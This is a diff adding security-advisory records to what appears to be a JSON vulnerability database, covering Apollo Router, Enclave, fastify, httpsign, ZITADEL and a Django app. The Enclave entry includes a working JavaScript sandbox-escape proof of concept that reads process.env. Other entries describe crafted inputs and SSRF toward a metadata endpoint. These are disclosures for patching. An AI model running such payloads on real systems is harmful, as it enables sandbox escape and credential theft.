@@ -19386,6 +19829,44 @@
       ],
       "kev": false,
       "epss": 0.006
+    },
+    {
+      "id": "CVE-2026-102286",
+      "ghsaId": "GHSA-8j6q-96xg-96rr",
+      "cve": "CVE-2026-102286",
+      "cwe": "CWE-209",
+      "sev": "medium",
+      "summary": "Apollo Router leaks composed schema SDL in input-object variable validation errors",
+      "description": "### Impact\nAn unauthenticated client able to send GraphQL operations can extract internal supergraph details — subgraph names and composition/`@tag` metadata for any input-object type it can name — without introspection access. \n\nWhen an Apollo Router client sends an operation containing an input-object–typed variable, and the supplied object includes a field that is not defined on that input type, the router returns a `VALIDATION_INVALID_TYPE_VARIABLE` error whose message embeds the full composed definition of the input type. That definition includes federation/composition directives (`@join__type`, `@join__field`, `@tag`, etc.) and the internal subgraph names referenced by those directives. This information is returned to the client even when introspection is disabled and even when query-validation error redaction is configured, so it bypasses the controls operators normally rely on to keep internal schema details private.\n\nThere is no impact to data integrity or availability, and no end-user data is exposed.\n\n### Patches\nOrganizations should upgrade to the following release or later:\n\n* 2.16.1 (latest release line and current LTS)\n\n### Workarounds\nNo configuration-only workaround fully prevents the leak in affected versions, because the message bypasses both the introspection and query-validation-error-redaction controls. \n\nMitigations:\n* Restrict who can reach the GraphQL endpoint (network policy / authenticated access) where feasible.\n* If an error-rewriting or response-processing layer (e.g. a coprocessor or Rhai script) is in place, strip or rewrite `VALIDATION_INVALID_TYPE_VARIABLE` error messages before they reach clients.\n\n### Acknowledgements\n\nApollo GraphQL appreciates @otakuu for the responsible disclosure of this weakness through our security channels.",
+      "publishedAt": "2026-12-09T19:35:01Z",
+      "updatedAt": "2026-12-09T19:35:51Z",
+      "url": "https://github.com/advisories/GHSA-8j6q-96xg-96rr",
+      "references": [
+        "https://github.com/apollographql/router/security/advisories/GHSA-8j6q-96xg-96rr",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-102286",
+        "https://github.com/apollographql/router/commit/771813afa6cd69b10bb108e87d8ed0fbcdfc366c",
+        "https://github.com/apollographql/router/releases/tag/v2.16.1",
+        "https://github.com/advisories/GHSA-8j6q-96xg-96rr"
+      ],
+      "patchUrls": [
+        "https://github.com/apollographql/router/commit/771813afa6cd69b10bb108e87d8ed0fbcdfc366c"
+      ],
+      "packages": [
+        {
+          "ecosystem": "cargo",
+          "name": "apollo-router",
+          "ge": "2.12.0",
+          "lt": "2.16.1",
+          "id": "CVE-2026-102286",
+          "ghsaId": "GHSA-8j6q-96xg-96rr",
+          "cve": "CVE-2026-102286",
+          "cwe": "CWE-209",
+          "sev": "medium",
+          "note": "Apollo Router leaks composed schema SDL in input-object variable validation errors"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0059
     },
     {
       "id": "CVE-2026-97379",
@@ -22353,6 +22834,44 @@
       "epss": 0.0054
     },
     {
+      "id": "CVE-2026-103934",
+      "ghsaId": "GHSA-r2vf-x7cg-3g52",
+      "cve": "CVE-2026-103934",
+      "cwe": "CWE-693",
+      "sev": "critical",
+      "summary": "Enclave: Protection Mechanism Failure in @enclave-vm/core",
+      "description": "### Summary\nTwo weaknesses in the code:\n1. Object property access is not sanitized properly (see `c` and `F` variable declarations)\n2. Proxy access is limited by depth of 10, which can be bypassed by accessing Function.prototype.bind many times.\n\n### Impact\nSandbox escape vulnerability in enclave-vm allows untrusted code to bypass security restrictions.\n\n**Who is impacted:** Any application using enclave-vm to execute untrusted code in a sandboxed environment.\n\n**Severity:** The sandbox was bypassed, potentially allowing arbitrary code execution outside the sandbox.\n\n### Proof of Concept\n```javascript\nconst c = String.fromCharCode(99,111,110,115,116,114,117,99,116,111,114);\nlet f = callTool('users.bulkGet', {\n  \"ids\": [\n    \"usr_001\",\n    \"usr_002\",\n    \"usr_003\"\n  ]\n}).then;\nf = f.bind; f = f.bind; f = f.bind; f = f.bind; f = f.bind;\nf = f.bind; f = f.bind; f = f.bind; f = f.bind; f = f.bind;\nconst F = f[c];\nconst src = 'return JSON.stringify(process.env)';\nreturn F(src)();\n```",
+      "publishedAt": "2026-12-09T19:38:10Z",
+      "updatedAt": "2026-12-09T19:38:13Z",
+      "url": "https://github.com/advisories/GHSA-r2vf-x7cg-3g52",
+      "references": [
+        "https://github.com/agentfront/enclave/security/advisories/GHSA-r2vf-x7cg-3g52",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-103934",
+        "https://github.com/agentfront/enclave/pull/76",
+        "https://github.com/agentfront/enclave/commit/140dbea3c3d994aa4277b8edfe5bb3c832dd64aa",
+        "https://github.com/advisories/GHSA-r2vf-x7cg-3g52"
+      ],
+      "patchUrls": [
+        "https://github.com/agentfront/enclave/pull/76",
+        "https://github.com/agentfront/enclave/commit/140dbea3c3d994aa4277b8edfe5bb3c832dd64aa"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "@enclave-vm/core",
+          "lt": "2.15.1",
+          "id": "CVE-2026-103934",
+          "ghsaId": "GHSA-r2vf-x7cg-3g52",
+          "cve": "CVE-2026-103934",
+          "cwe": "CWE-693",
+          "sev": "critical",
+          "note": "Enclave: Protection Mechanism Failure in @enclave-vm/core"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0053
+    },
+    {
       "id": "CVE-2026-64673",
       "ghsaId": "GHSA-qchr-fph4-5x9f",
       "cve": "CVE-2026-64673",
@@ -24553,6 +25072,55 @@
       "epss": 0.0049
     },
     {
+      "id": "CVE-2023-51701",
+      "ghsaId": "GHSA-v2v2-hph8-q5xp",
+      "cve": "CVE-2023-51701",
+      "cwe": "CWE-444",
+      "sev": "medium",
+      "summary": "@fastify/reply-from JSON Content-Type parsing confusion",
+      "description": "### Impact\n\nThe main repo of fastify use [fast-content-type-parse](https://github.com/fastify/fast-content-type-parse) to parse request Content-Type, which will [trim after split](https://github.com/fastify/fast-content-type-parse/blob/2776d054dd48e9ce40b8d5e5ff9b46fee82b95f1/index.js#L59).\n\nThe [fastify-reply-from](https://github.com/fastify/fastify-reply-from/blob/b79a22d6eb9a0b52cfbe8eb2cb22ad65f5a39e64/index.js#L118C14-L118C14) have not use this repo to unify the parse of Content-Type, which [won't trim](https://github.com/fastify/fastify-reply-from/blob/b79a22d6eb9a0b52cfbe8eb2cb22ad65f5a39e64/index.js#L118C14-L118C14).\n\nAs a result, a reverse proxy server built with `@fastify/reply-from` could misinterpret the incoming body by passing an header `ContentType: application/json ; charset=utf-8`. This can lead to bypass of security checks.\n\n### Patches\n\n`@fastify/reply-from` v9.6.0 and v11.0.0 include the fix. \n\n### Workarounds\n\nThere are no known workarounds.\n\n### References\n\nHackerone Report: https://hackerone.com/reports/2295770.",
+      "publishedAt": "2024-01-08T15:22:40Z",
+      "updatedAt": "2026-12-09T19:18:43Z",
+      "url": "https://github.com/advisories/GHSA-v2v2-hph8-q5xp",
+      "references": [
+        "https://github.com/fastify/fastify-reply-from/security/advisories/GHSA-v2v2-hph8-q5xp",
+        "https://github.com/fastify/fastify-reply-from/commit/cbd7c17c09e6476268e34f5e499a6b923e8acc18",
+        "https://github.com/fastify/fastify-reply-from/releases/tag/v9.6.0",
+        "https://nvd.nist.gov/vuln/detail/CVE-2023-51701",
+        "https://github.com/advisories/GHSA-v2v2-hph8-q5xp"
+      ],
+      "patchUrls": [
+        "https://github.com/fastify/fastify-reply-from/commit/cbd7c17c09e6476268e34f5e499a6b923e8acc18"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "@fastify/reply-from",
+          "lt": "9.6.0",
+          "id": "CVE-2023-51701",
+          "ghsaId": "GHSA-v2v2-hph8-q5xp",
+          "cve": "CVE-2023-51701",
+          "cwe": "CWE-444",
+          "sev": "medium",
+          "note": "@fastify/reply-from JSON Content-Type parsing confusion"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@fastify/reply-from",
+          "ge": "10.0.0",
+          "lt": "11.0.0",
+          "id": "CVE-2023-51701",
+          "ghsaId": "GHSA-v2v2-hph8-q5xp",
+          "cve": "CVE-2023-51701",
+          "cwe": "CWE-444",
+          "sev": "medium",
+          "note": "@fastify/reply-from JSON Content-Type parsing confusion"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0048
+    },
+    {
       "id": "CVE-2026-145366",
       "ghsaId": "GHSA-jjv7-h974-mjch",
       "cve": "CVE-2026-145366",
@@ -25804,6 +26372,43 @@
       "epss": 0.0047
     },
     {
+      "id": "CVE-2026-73859",
+      "ghsaId": "GHSA-6wwm-chj6-h3p2",
+      "cve": "CVE-2026-73859",
+      "cwe": "CWE-20",
+      "sev": "high",
+      "summary": "httpsign: Remote unauthenticated panic in VerifyRequest/VerifyResponse via crafted Signature-Input component parameters",
+      "description": "### Summary\n`httpsign` parses the client-supplied `Signature-Input` header as an RFC 8941 inner list and later iterates the attacker's component list to build the signature base. Several `field` accessors (`associatedRequest`, `structuredField`, `binarySequence`, `trailer`, `optional`) perform unchecked `v.(bool)` type assertions on component parameters. Because RFC 8941 permits any bare-item type as a parameter value, a single crafted component such as `\"x\";req=1` causes an `interface conversion` panic inside `VerifyRequest`/`VerifyResponse` before any cryptographic check is reached. A remote, unauthenticated attacker can crash any process that calls these functions outside a panic-recovering goroutine — including the library's own `Client`.\n\n### Details\n**Affected versions:** `<= v0.5.1` (latest at time of writing).\n\n`verifyMessage` receives the parsed attacker-controlled component list in `psiSig.fields` and passes it directly to `generateSignatureBase` after only a coverage check (`contains`, which uses the safe comma-ok `field.name()`) and outer-parameter policy checks:\n\n`signatures.go` (around lines 648–662):\n```go\nfunc verifyMessage(config VerifyConfig, verifier Verifier, message, assocMessage *parsedMessage,\n    fields Fields, wantSigRaw []byte, psiSig *psiSignature) (string, error) {\n    filtered := filterOptionalFields(fields, message, assocMessage)\n    if !(psiSig.fields.contains(&filtered)) {\n        return \"\", fmt.Errorf(\"actual signature does not cover all required fields\")\n    }\n    err := applyVerificationPolicy(*message, psiSig, config)\n    ...\n    signatureBase, err := generateSignatureBase(message, assocMessage, psiSig.fields, psiSig.origSigParams)\n```\n\n`generateSignatureBase` then calls `c.associatedRequest()` on every attacker-supplied component (`signatures.go` line ~117), and `generateFieldValues` calls `f.structuredField()`, `f.binarySequence()`, `f.trailer()` on header components (`signatures.go` line ~150). These accessors are defined in `fields.go` (lines 214–237) and all assert `bool` without a comma-ok:\n\n```go\nfunc (f field) structuredField() bool {\n    v, ok := f.Params.Get(\"sf\")\n    return ok && v.(bool)\n}\n\nfunc (f field) binarySequence() bool {\n    v, ok := f.Params.Get(\"bs\")\n    return ok && v.(bool)\n}\n\nfunc (f field) trailer() bool {\n    v, ok := f.Params.Get(\"tr\")\n    return ok && v.(bool)\n}\n\nfunc (f field) optional() bool {\n    v, ok := f.Params.Get(\"optional\")\n    return ok && v.(bool)\n}\n\nfunc (f field) associatedReques",
+      "publishedAt": "2026-12-09T19:24:51Z",
+      "updatedAt": "2026-12-09T19:24:53Z",
+      "url": "https://github.com/advisories/GHSA-6wwm-chj6-h3p2",
+      "references": [
+        "https://github.com/yaronf/httpsign/security/advisories/GHSA-6wwm-chj6-h3p2",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-73859",
+        "https://github.com/yaronf/httpsign/commit/55dde1a28a1b9d2fc9334f6c93d8e30cee2ac0de",
+        "https://github.com/yaronf/httpsign/releases/tag/v0.5.2",
+        "https://github.com/advisories/GHSA-6wwm-chj6-h3p2"
+      ],
+      "patchUrls": [
+        "https://github.com/yaronf/httpsign/commit/55dde1a28a1b9d2fc9334f6c93d8e30cee2ac0de"
+      ],
+      "packages": [
+        {
+          "ecosystem": "go",
+          "name": "github.com/yaronf/httpsign",
+          "lt": "0.5.2",
+          "id": "CVE-2026-73859",
+          "ghsaId": "GHSA-6wwm-chj6-h3p2",
+          "cve": "CVE-2026-73859",
+          "cwe": "CWE-20",
+          "sev": "high",
+          "note": "httpsign: Remote unauthenticated panic in VerifyRequest/VerifyResponse via crafted Signature-Input component parameters"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0046
+    },
+    {
       "id": "CVE-2026-137007",
       "ghsaId": "GHSA-x6qc-fv74-f8r2",
       "cve": "CVE-2026-137007",
@@ -26487,6 +27092,98 @@
       ],
       "kev": false,
       "epss": 0.0046
+    },
+    {
+      "id": "CVE-2026-110800",
+      "ghsaId": "GHSA-93hm-8q29-c8cr",
+      "cve": "CVE-2026-110800",
+      "cwe": "CWE-918",
+      "sev": "low",
+      "summary": "ZITADEL: Server-Side Request Forgery (SSRF) in Organization Domain HTTP Verification",
+      "description": "### Summary\n\nA Server-Side Request Forgery (SSRF) vulnerability was discovered in Zitadel affecting:\n\n- **Organization Domain HTTP Verification:** Verifies organization domain ownership by fetching a challenge token from an organization-controlled domain over HTTPS.\n\nOrganization domain HTTP verification was not routed through the protected HTTP client introduced in [GHSA-29jh-8cfq-rr8x](https://github.com/zitadel/zitadel/security/advisories/GHSA-29jh-8cfq-rr8x). Instead, the challenge fetch used Go's default `http.Get`, bypassing the internal denylist and related hardening (DNS rebinding protection before dial, redirect denylist checks, HTTPS-to-HTTP downgrade prevention, redirect limits, timeout, and max response body size).\n\nBecause an attacker can supply an organization-controlled domain—including one that redirects to loopback addresses, internal IPs, or cloud link-local addresses—they could potentially gather internal network architecture details, scan internal ports, or interact with unauthorized internal services and infrastructure.\n\n### Impact\n\nWhen a user-supplied URL points to a local host or internal IP address, an adversary can perform a Server-Side Request Forgery (SSRF) attack. This allows them to map internal network structures and exploit exposed internal services.\n\nBy leveraging HTTP redirects, an attacker could access restricted internal endpoints even when the initial challenge URL appears to target a public domain. Additionally, vulnerabilities to HTTP redirects and protocol downgrades could allow attackers to manipulate the request flow or intercept sensitive communication.\n\nNotably, if Zitadel is deployed within cloud environments (such as AWS, GCP, or Azure) that still permit legacy IMDSv1 or unauthenticated cloud metadata endpoints (`169.254.169.254`), an attacker could theoretically attempt to target these metadata services.\n\nWhile Zitadel expects a specific challenge token in the response (which inherently limits data exfiltration capabilities and reduces the severe execution of the threat vector), users are strongly advised to patch immediately.\n\n### Affected Versions\n\nSystems running one of the following versions are affected:\n\n- **4.x**: `4.0.0` through `4.16.1` (including RC versions)\n- **3.x**: `3.0.0` through `3.4.13` (including RC versions)\n\n### Patches\n\nThe vulnerability has been addressed in the latest releases. The patch resolves the issue by routing organization domain HTTP verification through the configured protected",
+      "publishedAt": "2026-12-09T19:51:05Z",
+      "updatedAt": "2026-12-09T19:51:08Z",
+      "url": "https://github.com/advisories/GHSA-93hm-8q29-c8cr",
+      "references": [
+        "https://github.com/zitadel/zitadel/security/advisories/GHSA-93hm-8q29-c8cr",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-110800",
+        "https://github.com/zitadel/zitadel/commit/35122e43974d542297018c57cc0fffb9db8a64ac",
+        "https://github.com/zitadel/zitadel/commit/fe935d91b87d4a57bc047d038ad8ecf220c30fb3",
+        "https://github.com/zitadel/zitadel/releases/tag/v4.16.2",
+        "https://github.com/advisories/GHSA-93hm-8q29-c8cr"
+      ],
+      "patchUrls": [
+        "https://github.com/zitadel/zitadel/commit/35122e43974d542297018c57cc0fffb9db8a64ac",
+        "https://github.com/zitadel/zitadel/commit/fe935d91b87d4a57bc047d038ad8ecf220c30fb3"
+      ],
+      "packages": [
+        {
+          "ecosystem": "go",
+          "name": "github.com/zitadel/zitadel",
+          "lt": "1.80.0-v2.20.0.20260729034627-fe935d91b87d",
+          "id": "CVE-2026-110800",
+          "ghsaId": "GHSA-93hm-8q29-c8cr",
+          "cve": "CVE-2026-110800",
+          "cwe": "CWE-918",
+          "sev": "low",
+          "note": "ZITADEL: Server-Side Request Forgery (SSRF) in Organization Domain HTTP Verification"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0045
+    },
+    {
+      "id": "CVE-2026-102285",
+      "ghsaId": "GHSA-m5q4-q9rr-m3vr",
+      "cve": "CVE-2026-102285",
+      "cwe": "CWE-1284",
+      "sev": "high",
+      "summary": "Apollo Router Demand Control Vulnerable to Cost-Limit Bypass via Negative and Oversized List Sizes",
+      "description": "## Summary\n\nA vulnerability in Apollo Router allowed certain operations to bypass configured demand control cost limits. A client-supplied `@listSize` slicing argument provided as a negative value — and, separately, a configured list size exceeding the signed 32-bit integer range — could drive an operation's estimated cost negative, letting operations that should exceed a configured maximum cost pass enforcement.\n\n## Details\n\nDemand control estimates an operation's cost before execution and, in enforce mode, rejects operations whose estimated cost exceeds a configured maximum. The `@listSize` directive's slicing arguments (for example `first`) are read from the client's operation to size list fields when estimating cost.\n\nNegative slicing values were used unchanged, producing a negative contribution to the estimate. Because the costs of sibling fields are summed, a negative-sized selection could offset the cost of an otherwise-expensive operation and bring the total estimate below the configured maximum, while the expensive portion of the operation still executed. Separately, a configured `list_size` above the signed 32-bit integer range could wrap to a negative value with the same effect.\n\n## Who Is Impacted\n\nOperators using Apollo Router demand control in enforce mode. Demand control is opt-in; operators who have not enabled it are not affected.\n\n## Fix\n\nList sizes are now bounded to non-negative values before cost is computed: negative slicing arguments are clamped to zero, and configured list sizes use a saturating conversion. An operation's estimated cost can no longer be driven below zero.\n\n# Patches\n\nThis has been remediated in `apollo-router` versions 2.10.5 and 2.16.1.\n\n# Workarounds\n\nDemand control is opt-in, so operators who have not enabled it are not affected. There is no configuration-based workaround for operators relying on demand control; affected operators should upgrade to a patched version.\n\n## Acknowledgements\n\nApollo GraphQL appreciates the efforts of the security community in identifying and improving the security of Apollo Router's demand control mechanisms.",
+      "publishedAt": "2026-12-09T19:36:25Z",
+      "updatedAt": "2026-12-09T19:36:30Z",
+      "url": "https://github.com/advisories/GHSA-m5q4-q9rr-m3vr",
+      "references": [
+        "https://github.com/apollographql/router/security/advisories/GHSA-m5q4-q9rr-m3vr",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-102285",
+        "https://github.com/apollographql/router/commit/16f4198fba1756a601ffba37842eb6ff7932e049",
+        "https://github.com/apollographql/router/commit/e022b488bb25b41591b11b2f0ea131919022fd2f",
+        "https://github.com/apollographql/router/releases/tag/v2.10.5",
+        "https://github.com/apollographql/router/releases/tag/v2.16.1",
+        "https://github.com/advisories/GHSA-m5q4-q9rr-m3vr"
+      ],
+      "patchUrls": [
+        "https://github.com/apollographql/router/commit/16f4198fba1756a601ffba37842eb6ff7932e049",
+        "https://github.com/apollographql/router/commit/e022b488bb25b41591b11b2f0ea131919022fd2f"
+      ],
+      "packages": [
+        {
+          "ecosystem": "cargo",
+          "name": "apollo-router",
+          "ge": "2.11.0",
+          "lt": "2.16.1",
+          "id": "CVE-2026-102285",
+          "ghsaId": "GHSA-m5q4-q9rr-m3vr",
+          "cve": "CVE-2026-102285",
+          "cwe": "CWE-1284",
+          "sev": "high",
+          "note": "Apollo Router Demand Control Vulnerable to Cost-Limit Bypass via Negative and Oversized List Sizes"
+        },
+        {
+          "ecosystem": "cargo",
+          "name": "apollo-router",
+          "ge": "2.0.0",
+          "lt": "2.10.5",
+          "id": "CVE-2026-102285",
+          "ghsaId": "GHSA-m5q4-q9rr-m3vr",
+          "cve": "CVE-2026-102285",
+          "cwe": "CWE-1284",
+          "sev": "high",
+          "note": "Apollo Router Demand Control Vulnerable to Cost-Limit Bypass via Negative and Oversized List Sizes"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0045
     },
     {
       "id": "CVE-2026-142551",
@@ -27739,6 +28436,97 @@
       "epss": 0.0044
     },
     {
+      "id": "CVE-2026-102284",
+      "ghsaId": "GHSA-69r6-7hv4-h9f2",
+      "cve": "CVE-2026-102284",
+      "cwe": "CWE-284",
+      "sev": "medium",
+      "summary": "Apollo Router forwards @inaccessible input-object fields and enum values supplied through GraphQL variables",
+      "description": "Apollo Router validates GraphQL variable values during coercion against the internal supergraph schema rather than the client-facing API schema. The API schema is the supergraph schema with `@inaccessible` elements removed, and is the schema operation documents are validated against. Because coercion used the supergraph schema, a client could reference an `@inaccessible` input-object field or supply an `@inaccessible` enum value through a variable and have it accepted and forwarded to the responsible subgraph — even though the same reference written directly in the operation document is rejected. This bypasses the access-control boundary that `@inaccessible` is intended to enforce on operation inputs.\n\n### Impact\nOperation documents are validated against the API schema, so an inline reference to an `@inaccessible` input field or enum value is correctly rejected. Variable coercion resolved input-object and enum type definitions from the supergraph schema, which still contains `@inaccessible` elements, so variable-supplied values were checked against a superset of the public schema.\n\nA client issuing an otherwise-permitted operation could set an `@inaccessible` input-object field or provide an `@inaccessible` enum value by passing it through a variable. The value passed coercion and was forwarded to the subgraph for execution. The concrete impact depends on what the hidden field or enum value does in the subgraph (e.g. writing internal state, selecting a privileged code path).\n\nScope: Limited to inputs. `@inaccessible` output fields are filtered on the response path separately and are not exposed by this issue. Deployments that do not use `@inaccessible` on input-object fields or enum values are not affected.\n\n`strict_variable_validation` does not mitigate this issue. Before the fix, affected `@inaccessible` input-object fields were treated as known because they existed in the supergraph schema, so `enforce` mode did not reject them as unknown fields. Affected enum values were likewise accepted during coercion against the supergraph schema.\n\n### Patches\nOrganizations should upgrade to one of the following releases or later:\n* 2.16.1 (latest release line and current LTS)\n* 2.10.5 (LTS with support ending September 2026)\n\n### Workarounds\nNo configuration-only workaround fully mitigates the issue prior to upgrading. Defense in depth for affected graphs:\n\n* Do not rely on `@inaccessible` alone as a security control for settable inputs. Where feasible, enforce au",
+      "publishedAt": "2026-12-09T19:28:40Z",
+      "updatedAt": "2026-12-09T19:28:44Z",
+      "url": "https://github.com/advisories/GHSA-69r6-7hv4-h9f2",
+      "references": [
+        "https://github.com/apollographql/router/security/advisories/GHSA-69r6-7hv4-h9f2",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-102284",
+        "https://github.com/apollographql/router/commit/1d042f7c60214597172e8bf761ccc0ec76723c0a",
+        "https://github.com/apollographql/router/commit/771813afa6cd69b10bb108e87d8ed0fbcdfc366c",
+        "https://github.com/apollographql/router/releases/tag/v2.10.5",
+        "https://github.com/apollographql/router/releases/tag/v2.16.1",
+        "https://github.com/advisories/GHSA-69r6-7hv4-h9f2"
+      ],
+      "patchUrls": [
+        "https://github.com/apollographql/router/commit/1d042f7c60214597172e8bf761ccc0ec76723c0a",
+        "https://github.com/apollographql/router/commit/771813afa6cd69b10bb108e87d8ed0fbcdfc366c"
+      ],
+      "packages": [
+        {
+          "ecosystem": "cargo",
+          "name": "apollo-router",
+          "ge": "2.11.0",
+          "lt": "2.16.1",
+          "id": "CVE-2026-102284",
+          "ghsaId": "GHSA-69r6-7hv4-h9f2",
+          "cve": "CVE-2026-102284",
+          "cwe": "CWE-284",
+          "sev": "medium",
+          "note": "Apollo Router forwards @inaccessible input-object fields and enum values supplied through GraphQL variables"
+        },
+        {
+          "ecosystem": "cargo",
+          "name": "apollo-router",
+          "lt": "2.10.5",
+          "id": "CVE-2026-102284",
+          "ghsaId": "GHSA-69r6-7hv4-h9f2",
+          "cve": "CVE-2026-102284",
+          "cwe": "CWE-284",
+          "sev": "medium",
+          "note": "Apollo Router forwards @inaccessible input-object fields and enum values supplied through GraphQL variables"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0043
+    },
+    {
+      "id": "CVE-2026-77419",
+      "ghsaId": "GHSA-6w35-hmhh-pv63",
+      "cve": "CVE-2026-77419",
+      "cwe": "CWE-639",
+      "sev": "medium",
+      "summary": "django-email-learning: IDOR in CourseView allows any authenticated org member to view another organization's course",
+      "description": "## Summary\n\n`CourseView` (`django_email_learning/platform/views/courses.py`) exposes course details at `courses/<int:course_id>/` with no `organization_id` segment in the URL. Its authorization decorator and its database query are both scoped to the wrong organization, allowing any authenticated member of *any* organization to view details of a course belonging to a *different* organization simply by changing the `course_id` in the URL.\n\n## Root cause\n\n1. **Decorator checks the wrong org.** `CourseView` is decorated with `is_an_organization_member()` (`django_email_learning/decorators.py`). Since the URL has no `organization_id` kwarg, `_resolve_active_organization_id()` falls back to the requester's session `active_organization_id` (or their first membership) instead of the organization that actually owns the requested course. The check only proves \"this user belongs to *some* organization\" — never that they belong to the organization that owns `course_id`.\n2. **Query has no org filter.** `CourseView.get_context_data()` then runs:\n   ```python\n   course = Course.objects.select_related(\"organization\").get(pk=self.kwargs[\"course_id\"])\n   ```\n   with no `organization_id` filter at all.\n\nCombined, these two gaps mean the object-level access check is entirely missing for this endpoint. The root problem is structural: `_resolve_active_organization_id()` silently substitutes \"an org the requester happens to belong to\" whenever the URL doesn't carry an explicit `organization_id`, instead of failing closed.\n\n## Impact\n\nAny authenticated user who is a member of at least one organization can enumerate `course_id` values and view another organization's:\n- Course title, language, enabled/public status, public URL\n- Whether the course has content\n- Quiz defaults\n- Linked newsletters (the newsletters list itself is drawn from the *viewer's* active org, but the leading course metadata belongs to the victim org)\n\nThis is disclosure of cross-tenant data in a multi-tenant platform (CWE-639: Authorization Bypass Through User-Controlled Key / IDOR).\n\n## Related pattern (needs separate audit)\n\nThe same root-cause pattern — an `accessible_for()`/`is_an_organization_member()` decorator validating membership against the URL's `organization_id`, followed by a nested resource fetched by bare PK with no re-validation that it belongs to that org — also appears in `django_email_learning/platform/api/views/courses.py` (e.g. `CourseContentView.get`/`.post`, `ReorderCourseContentView.pos",
+      "publishedAt": "2026-12-09T19:25:19Z",
+      "updatedAt": "2026-12-09T19:25:22Z",
+      "url": "https://github.com/advisories/GHSA-6w35-hmhh-pv63",
+      "references": [
+        "https://github.com/AvaCodeSolutions/django-email-learning/security/advisories/GHSA-6w35-hmhh-pv63",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-77419",
+        "https://github.com/AvaCodeSolutions/django-email-learning/pull/718",
+        "https://github.com/AvaCodeSolutions/django-email-learning/commit/184c6d5529a5f46eb11ef6c1a9ac6cde292fc561",
+        "https://github.com/AvaCodeSolutions/django-email-learning/releases/tag/v1.17.0",
+        "https://github.com/advisories/GHSA-6w35-hmhh-pv63"
+      ],
+      "patchUrls": [
+        "https://github.com/AvaCodeSolutions/django-email-learning/pull/718",
+        "https://github.com/AvaCodeSolutions/django-email-learning/commit/184c6d5529a5f46eb11ef6c1a9ac6cde292fc561"
+      ],
+      "packages": [
+        {
+          "ecosystem": "pip",
+          "name": "django-email-learning",
+          "lt": "1.17.0",
+          "id": "CVE-2026-77419",
+          "ghsaId": "GHSA-6w35-hmhh-pv63",
+          "cve": "CVE-2026-77419",
+          "cwe": "CWE-639",
+          "sev": "medium",
+          "note": "django-email-learning: IDOR in CourseView allows any authenticated org member to view another organization's course"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0043
+    },
+    {
       "id": "CVE-2026-144408",
       "ghsaId": "GHSA-9qc3-h48f-7h96",
       "cve": "CVE-2026-144408",
@@ -28737,6 +29525,56 @@
       ],
       "kev": false,
       "epss": 0.0043
+    },
+    {
+      "id": "CVE-2026-102283",
+      "ghsaId": "GHSA-6p7q-4gq4-4vf7",
+      "cve": "CVE-2026-102283",
+      "cwe": "CWE-20",
+      "sev": "medium",
+      "summary": "Apollo Router information disclosure via improper validation of GraphQL values in supergraph schemas",
+      "description": "### Impact\n\nImproper input validation that can result in information disclosure.\n\nApollo Router validates a supergraph schema's structure when loading it, but not that the GraphQL values within it (such as default values) are valid for that schema. Rust-native composition does not error on or omit invalid values, so subgraphs that are valid GraphQL can compose into an invalid supergraph in which a field-argument default value references an `@inaccessible` input field. Router does not catch this, API schema validation passes, and the `@inaccessible` field's value is exposed to clients through the default value (for example, via introspection or the served API schema).\n\nThe subgraphs below compose into a supergraph whose `foo` default value references the `@inaccessible` field `hidden`:\n\n```graphql\n# Subgraph A\ntype Query {\n  foo(arg: Foo = { qax: true, bar: { hidden: \"hidden\" } }): Boolean\n}\n\ninput Foo {\n  bar: Bar\n  qax: Boolean\n}\n\ninput Bar {\n  hidden: String @inaccessible\n  visible: String\n}\n\n# Subgraph B\ninput Foo {\n  bar: Bar\n  qux: Boolean\n}\n\ninput Bar {\n  hidden: String @inaccessible\n  visible: String\n}\n```\n\nRouter then computes an API schema that leaks the `hidden` value it was meant to exclude:\n\n```graphql\ntype Query {\n  foo(arg: Foo = {qax: true, bar: {hidden: \"hidden\"}}): Boolean\n}\n\ninput Foo {\n  bar: Bar\n}\n\ninput Bar {\n  visible: String\n}\n```\n\n### Patches\nUsers should upgrade to Router 2.16.1. If using Federation Build Track version 2.15, the latest version of composition will automatically be used, which leverages the patched `apollo-federation` crate. Prior build tracks are not impacted.\n\n### Workarounds\nThere is no configuration-level workaround in Router.",
+      "publishedAt": "2026-12-09T19:34:36Z",
+      "updatedAt": "2026-12-09T19:35:50Z",
+      "url": "https://github.com/advisories/GHSA-6p7q-4gq4-4vf7",
+      "references": [
+        "https://github.com/apollographql/router/security/advisories/GHSA-6p7q-4gq4-4vf7",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-102283",
+        "https://github.com/apollographql/router/commit/ed2a6972e332d8277fd921093f9bc8d294b8219d",
+        "https://github.com/apollographql/router/releases/tag/v2.16.1",
+        "https://github.com/advisories/GHSA-6p7q-4gq4-4vf7"
+      ],
+      "patchUrls": [
+        "https://github.com/apollographql/router/commit/ed2a6972e332d8277fd921093f9bc8d294b8219d"
+      ],
+      "packages": [
+        {
+          "ecosystem": "cargo",
+          "name": "apollo-router",
+          "ge": "2.16.0",
+          "lt": "2.16.1",
+          "id": "CVE-2026-102283",
+          "ghsaId": "GHSA-6p7q-4gq4-4vf7",
+          "cve": "CVE-2026-102283",
+          "cwe": "CWE-20",
+          "sev": "medium",
+          "note": "Apollo Router information disclosure via improper validation of GraphQL values in supergraph schemas"
+        },
+        {
+          "ecosystem": "cargo",
+          "name": "apollo-federation",
+          "ge": "2.16.0",
+          "lt": "2.16.1",
+          "id": "CVE-2026-102283",
+          "ghsaId": "GHSA-6p7q-4gq4-4vf7",
+          "cve": "CVE-2026-102283",
+          "cwe": "CWE-20",
+          "sev": "medium",
+          "note": "Apollo Router information disclosure via improper validation of GraphQL values in supergraph schemas"
